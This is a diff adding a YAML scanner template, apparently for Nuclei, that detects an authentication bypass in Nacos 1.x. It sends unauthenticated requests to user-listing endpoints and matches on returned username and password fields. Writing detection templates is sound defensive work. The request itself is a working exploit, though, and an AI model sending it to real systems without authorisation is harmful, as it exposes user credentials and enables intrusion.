@@ -1,0 +1,31 @@
+id: nacos-auth-bypass
+info:
+  name: Nacos 1.x - Authentication Bypass
+  severity: critical
+  tags:
+  - nacos
+  - auth-bypass
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/nacos/v1/auth/users?pageNo=1&pageSize=9'
+  - '{{BaseURL}}/v1/auth/users?pageNo=1&pageSize=9'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"totalCount":'
+    - '"username":'
+    - '"password":'
+    - '"pagesAvailable":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
